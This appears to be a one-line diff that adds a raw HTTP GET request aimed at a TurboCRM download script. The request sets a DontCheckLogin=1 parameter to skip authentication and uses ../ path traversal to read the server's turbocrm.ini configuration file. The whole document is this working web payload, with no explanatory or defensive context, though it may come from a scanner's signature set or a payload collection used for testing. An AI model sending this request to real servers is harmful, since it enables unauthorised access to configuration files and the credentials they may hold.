@@ -1,0 +1,1 @@
+GET /pub/downloadfile.php?DontCheckLogin=1&url=/datacache/../../../tsvr/turbocrm.ini HTTP/1.1
